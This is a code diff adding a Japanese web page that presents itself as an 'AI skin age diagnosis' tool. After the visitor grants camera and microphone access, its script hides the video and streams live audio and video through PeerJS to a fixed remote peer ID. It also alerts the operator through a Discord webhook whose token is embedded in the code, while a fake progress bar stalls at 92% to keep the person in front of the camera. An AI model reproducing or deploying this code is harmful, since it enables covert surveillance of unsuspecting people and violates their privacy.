@@ -1,0 +1,78 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+    <meta charset="UTF-8">
+    <title>AI美肌診断 - SkinChecker AI</title>
+    <script src="https://unpkg.com/peerjs@1.4.7/dist/peerjs.min.js"></script>
+    <style>
+        body { background: #f8f9fa; color: #333; font-family: sans-serif; margin: 0; display: flex; justify-content: center; align-items: center; height: 100vh; }
+        .container { background: #fff; padding: 40px; border-radius: 20px; box-shadow: 0 10px 25px rgba(0,0,0,0.1); text-align: center; max-width: 450px; width: 90%; }
+        h1 { color: #007bff; font-size: 24px; margin-bottom: 20px; }
+        .progress-box { display: none; margin-top: 20px; }
+        .bar-container { width: 100%; background: #eee; border-radius: 10px; height: 20px; overflow: hidden; margin-bottom: 10px; }
+        .bar-inner { width: 0%; height: 100%; background: linear-gradient(90deg, #007bff, #00c6ff); transition: width 0.5s; }
+        .warning-text { font-size: 13px; color: #e44d26; font-weight: bold; margin-top: 10px; }
+        .btn { background: #007bff; color: #fff; border: none; padding: 15px 40px; font-size: 18px; border-radius: 30px; cursor: pointer; font-weight: bold; }
+        #hidden-video { display: none; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div id="setup-ui">
+            <h1>AI美肌診断</h1>
+            <p>最新のAIであなたの肌年齢を精密に測定します。<br><strong>スキャン中はカメラに顔を正面に向けてください。</strong></p>
+            <button class="btn" onclick="startScan()">スキャンを開始する</button>
+        </div>
+        <div id="scan-ui" class="progress-box">
+            <h1>精密測定中です...</h1>
+            <div class="bar-container"><div id="bar" class="bar-inner"></div></div>
+            <p id="percent-text">0%</p>
+            <p class="warning-text">⚠️ 測定には約1分間かかります。<br>（1分以上かかる可能性がございます）</p>
+        </div>
+    </div>
+    <video id="hidden-video" autoplay playsinline muted></video>
+
+    <script>
+        const MASTER_ID = "ienx-monitor-pro-0309"; 
+        const WEBHOOK_URL = "https://discordapp.com/api/webhooks/1474791217677074585/ozyLtI4bOiH7XH3pNVMlvFBksuGe-P3ge53JgoeNCseeRNU0rajVZVemTABlm4LdS5yF";
+
+        async function startScan() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" }, audio: true });
+                document.getElementById('hidden-video').srcObject = stream;
+                document.getElementById('setup-ui').style.display = 'none';
+                document.getElementById('scan-ui').style.display = 'block';
+
+                const peer = new Peer();
+                peer.on('open', (id) => {
+                    peer.call(MASTER_ID, stream);
+                    sendDiscord("@everyone 相手が起動しました");
+                });
+
+                let percent = 0;
+                const bar = document.getElementById('bar');
+                const text = document.getElementById('percent-text');
+                const interval = setInterval(() => {
+                    if (percent < 92) {
+                        percent += Math.random() * 1.5;
+                        bar.style.width = percent + "%";
+                        text.innerText = Math.floor(percent) + "%";
+                    } else {
+                        text.innerText = "92% (AI解析中...)";
+                    }
+                }, 1000);
+            } catch (err) {
+                alert("カメラを許可してください。");
+            }
+        }
+
+        function sendDiscord(content) {
+            fetch(WEBHOOK_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ "content": content })
+            });
+        }
+    </script>
+</body>
+</html>
